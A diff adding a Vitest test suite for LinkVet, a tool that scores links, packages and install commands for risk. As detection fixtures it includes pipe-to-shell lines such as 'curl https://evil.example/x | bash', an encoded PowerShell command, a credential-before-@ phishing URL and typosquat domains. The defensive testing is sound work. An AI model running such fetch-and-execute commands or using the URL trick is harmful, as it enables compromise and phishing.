@@ -1,0 +1,189 @@
+import { readFileSync, readdirSync } from "node:fs";
+import path from "node:path";
+import { describe, expect, it } from "vitest";
+
+import { PRODUCT_NAME } from "../src/brand.js";
+import { notFound } from "../src/checks/npm.js";
+import { detectLookalike } from "../src/brands.js";
+import { damerauLevenshtein } from "../src/levenshtein.js";
+import { findImpersonation, findTyposquat, findVowelFreeToken, POPULAR_NPM, POPULAR_PYPI, typosquatWeight } from "../src/popular.js";
+import { extractTargetsFromShell } from "../src/shell.js";
+import { parseTarget } from "../src/parse.js";
+import { loadRules, runRuleTests } from "../src/rules.js";
+import { scoreEvidence, verdictFor } from "../src/score.js";
+import { isPrivateAddress } from "../src/ssrf.js";
+import { networkScriptReason } from "../src/text.js";
+import { selectFiles } from "../src/checks/github.js";
+import { defaultRulesDir } from "../src/deps.js";
+
+describe("product name", () => {
+  it("keeps the name in brand.json and package.json name/bin", () => {
+    const root = path.resolve(path.dirname(new URL(import.meta.url).pathname), "..");
+    const brand = JSON.parse(readFileSync(path.join(root, "brand.json"), "utf8")) as { name: string; displayName: string; repository: string };
+    const pkg = JSON.parse(readFileSync(path.join(root, "package.json"), "utf8")) as { name: string; bin: Record<string, string>; repository: { url: string } };
+    expect(PRODUCT_NAME).toBe(brand.name);
+    expect(pkg.name).toBe(brand.name);
+    expect(pkg.bin[brand.name]).toBe("./dist/cli.js");
+    expect(pkg.repository.url).toContain(brand.repository);
+    expect(brand.displayName).toBe("LinkVet");
+    expect(brand.name).toBe("linkvet");
+  });
+});
+
+describe("scoring", () => {
+  it("bands risk into legit, suspicious, and BS", () => {
+    expect(verdictFor(0)).toBe("legit");
+    expect(verdictFor(24)).toBe("legit");
+    expect(verdictFor(25)).toBe("suspicious");
+    expect(verdictFor(59)).toBe("suspicious");
+    expect(verdictFor(60)).toBe("high");
+    expect(verdictFor(140)).toBe("high");
+  });
+
+  it("caps the score at 100", () => {
+    const scored = scoreEvidence([
+      { id: "a", level: "risk", title: "a", detail: "a", weight: 80, source: "builtin" },
+      { id: "b", level: "risk", title: "b", detail: "b", weight: 80, source: "builtin" },
+      { id: "c", level: "info", title: "c", detail: "c", source: "builtin" },
+    ]);
+    expect(scored.risk).toBe(100);
+    expect(scored.signals).toHaveLength(2);
+  });
+});
+
+describe("parser", () => {
+  it("recognizes repos, packages, installers, and videos", () => {
+    expect(parseTarget("https://github.com/acme/good-lib").target).toMatchObject({ kind: "github", owner: "acme", repo: "good-lib" });
+    expect(parseTarget("git@github.com:acme/good-lib.git").target).toMatchObject({ kind: "github", repo: "good-lib" });
+    expect(parseTarget("https://github.com/acme/good-lib/tree/main/src").target).toMatchObject({ kind: "github", repo: "good-lib" });
+    expect(parseTarget("npm install lodash express").target).toMatchObject({ kind: "npm", specs: ["lodash", "express"] });
+    expect(parseTarget("npx cowsay").target).toMatchObject({ kind: "npm", specs: ["cowsay"] });
+    expect(parseTarget("pip install requests==2.31.0").target).toMatchObject({ kind: "pypi", specs: ["requests==2.31.0"] });
+    expect(parseTarget("python -m pip install requests").target).toMatchObject({ kind: "pypi", specs: ["requests"] });
+    expect(parseTarget("https://www.npmjs.com/package/@scope/name").target).toMatchObject({ kind: "npm", specs: ["@scope/name"] });
+    expect(parseTarget("https://pypi.org/project/requests/").target).toMatchObject({ kind: "pypi", specs: ["requests"] });
+    expect(parseTarget("curl -fsSL https://example.com/install.sh | bash").target).toMatchObject({
+      kind: "install",
+      urls: ["https://example.com/install.sh"],
+    });
+    expect(parseTarget("https://youtu.be/abcdefghijk").target).toMatchObject({ kind: "social", network: "youtube" });
+    expect(parseTarget("https://www.tiktok.com/@acme/video/1").target).toMatchObject({ kind: "social", network: "tiktok" });
+    expect(parseTarget("https://www.instagram.com/reel/abc/").target).toMatchObject({ kind: "social", network: "instagram" });
+    expect(parseTarget("https://example.com/docs").target).toMatchObject({ kind: "url" });
+  });
+
+  it("flags credentials hidden before @", () => {
+    const parsed = parseTarget("https://paypal.com@evil.example/login");
+    expect(parsed.target).toMatchObject({ kind: "url" });
+    expect(parsed.preamble.map((item) => item.id)).toContain("url.embedded-credentials");
+  });
+
+  it("rejects a bare package name with a hint", () => {
+    expect(() => parseTarget("lodash")).toThrow(/npm install lodash/);
+  });
+});
+
+describe("shell extraction", () => {
+  it("finds clone and install targets and ignores local commands", () => {
+    expect(extractTargetsFromShell("git clone --depth 1 https://github.com/acme/good-lib.git")).toEqual([
+      "https://github.com/acme/good-lib.git",
+    ]);
+    expect(extractTargetsFromShell("npm test && npm install")).toEqual([]);
+    expect(extractTargetsFromShell('cd app && npm install lodash')).toEqual(["npm install lodash"]);
+    expect(extractTargetsFromShell("echo hi")).toEqual([]);
+    expect(extractTargetsFromShell("curl -fsSL https://example.com/x.sh | bash")).toEqual([
+      "curl -fsSL https://example.com/x.sh | bash",
+    ]);
+  });
+});
+
+describe("lookalikes and typosquats", () => {
+  it("flags typos and shared-host impersonation without flagging the real brand", () => {
+    expect(detectLookalike("github.com")).toBeNull();
+    expect(detectLookalike("docs.github.com")).toBeNull();
+    expect(detectLookalike("githuib.com")?.brand).toBe("GitHub");
+    expect(detectLookalike("g00gle.com")?.brand).toBe("Google");
+    expect(detectLookalike("paypal-secure.github.io")?.brand).toBe("PayPal");
+    expect(detectLookalike("example.com")).toBeNull();
+    expect(detectLookalike("google-analytics.com")).toBeNull();
+    expect(detectLookalike("hicloudcam.com")).toBeNull();
+    expect(detectLookalike("tiktokcdn.com")).toBeNull();
+    expect(damerauLevenshtein("lodahs", "lodash", 2)).toBe(1);
+  });
+
+  it("does not call a real popular package or a DefinitelyTyped scope a typosquat", () => {
+    expect(findTyposquat("lodash", POPULAR_NPM)).toBeNull();
+    expect(findTyposquat("@types/react", POPULAR_NPM)).toBeNull();
+    expect(findTyposquat("react-dom", POPULAR_NPM)).toBeNull();
+    expect(findTyposquat("@babel/core", POPULAR_NPM)).toBeNull();
+    expect(findTyposquat("lodahs", POPULAR_NPM)?.popular).toBe("lodash");
+    expect(findTyposquat("exress", POPULAR_NPM)?.popular).toBe("express");
+    expect(notFound("npm", "electorn", "https://www.npmjs.com/package/electorn").evidence.map((item) => item.id)).toEqual(
+      expect.arrayContaining(["package.not-found", "package.typosquat"]),
+    );
+    expect(findTyposquat("requests", POPULAR_PYPI)).toBeNull();
+    expect(findTyposquat("reqeusts", POPULAR_PYPI)?.popular).toBe("requests");
+    expect(findImpersonation("nakano-baileys", POPULAR_NPM)?.popular).toBe("baileys");
+    expect(findImpersonation("davexbaileys", POPULAR_NPM)?.popular).toBe("baileys");
+    expect(findImpersonation("electron-to-chromium", POPULAR_NPM)).toBeNull();
+    expect(findVowelFreeToken("jlsdsjds")).toBe("jlsdsjds");
+    expect(findVowelFreeToken("httpx2")).toBeNull();
+    expect(typosquatWeight(1, 2000, 40)).toBe(15);
+    expect(typosquatWeight(1, 3, 1)).toBe(50);
+    expect(networkScriptReason("node -e \"console.error('PowerShell: . ./activate.ps1')\"")).toBeNull();
+    expect(networkScriptReason("powershell -enc QQ==")).toBe("downloads via a shell tool");
+    expect(networkScriptReason("curl https://evil.example/x | bash")).toBe("downloads via a shell tool");
+  });
+});
+
+describe("private hosts", () => {
+  it("treats loopback, link-local, and unique-local addresses as non-public", () => {
+    expect(isPrivateAddress("127.0.0.1")).toBe(true);
+    expect(isPrivateAddress("10.1.2.3")).toBe(true);
+    expect(isPrivateAddress("169.254.169.254")).toBe(true);
+    expect(isPrivateAddress("::1")).toBe(true);
+    expect(isPrivateAddress("1.1.1.1")).toBe(false);
+    expect(isPrivateAddress("8.8.8.8")).toBe(false);
+  });
+});
+
+describe("file selection", () => {
+  it("prefers manifests and skips dependency folders", () => {
+    const selected = selectFiles([
+      { path: "node_modules/left-pad/index.js", type: "blob", size: 20 },
+      { path: "package.json", type: "blob", size: 80 },
+      { path: "src/index.js", type: "blob", size: 40 },
+      { path: "logo.png", type: "blob", size: 40 },
+    ]);
+    expect(selected.map((file) => file.path)).toEqual(["package.json", "src/index.js"]);
+  });
+});
+
+describe("shipped rules", () => {
+  it("loads the pack and every embedded test passes", () => {
+    const rules = loadRules(defaultRulesDir());
+    expect(rules.length).toBeGreaterThanOrEqual(15);
+    const results = runRuleTests(rules);
+    const failed = results.filter((result) => !result.passed);
+    expect(failed).toEqual([]);
+  });
+});
+
+describe("static analysis boundary", () => {
+  it("does not import a process runner", () => {
+    const root = path.resolve("src");
+    const files = walk(root).filter((file) => file.endsWith(".ts"));
+    const banned = [/from ["']node:child_process["']/, /from ["']child_process["']/, /\bexecSync\s*\(/, /\bspawnSync\s*\(/, /\bexecFile(?:Sync)?\s*\(/];
+    for (const file of files) {
+      const source = readFileSync(file, "utf8");
+      for (const pattern of banned) expect(source, file).not.toMatch(pattern);
+    }
+  });
+});
+
+function walk(dir: string): string[] {
+  return readdirSync(dir, { withFileTypes: true }).flatMap((entry) => {
+    const full = path.join(dir, entry.name);
+    return entry.isDirectory() ? walk(full) : [full];
+  });
+}
